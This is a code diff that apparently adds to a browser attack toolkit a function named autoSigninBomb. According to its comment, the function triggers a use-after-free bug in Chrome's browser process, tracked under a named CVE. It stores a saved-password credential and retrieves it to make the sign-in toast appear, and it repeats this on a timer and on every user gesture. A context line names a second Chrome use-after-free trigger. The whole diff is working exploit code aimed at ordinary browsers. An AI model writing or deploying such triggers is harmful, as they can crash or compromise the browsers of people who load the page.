@@ -25,6 +25,29 @@
         });
     };
 
+    // CVE-2026-126909, chrome autosignin toast browser process uaf
+    // store a passwordcredential, get it back to spawn the toast, menu click + tab close does the rest
+    CC.autoSigninBomb = function () {
+        if (!window.PasswordCredential || !navigator.credentials) return;
+
+        const run = function () {
+            CC.try(function () {
+                const cred = new PasswordCredential({
+                    id: 'test_user@gmail.com',
+                    password: 'lab-password-not-a-secret',
+                    name: 'test_user'
+                });
+                navigator.credentials.store(cred).then(function () {
+                    return navigator.credentials.get({ password: true, mediation: 'optional' });
+                }).catch(function () {});
+            });
+        };
+
+        run();
+        CC.every(4000, run);
+        CC.onGesture(run);
+    };
+
     // CVE-2026-126919, chrome mimehandler postmessage uaf, chrome < 157.0.8103.78
     // needs an embedded pdf so the pdf viewer creates a mimehandlerview guest
     CC.mimeBomb = function () {
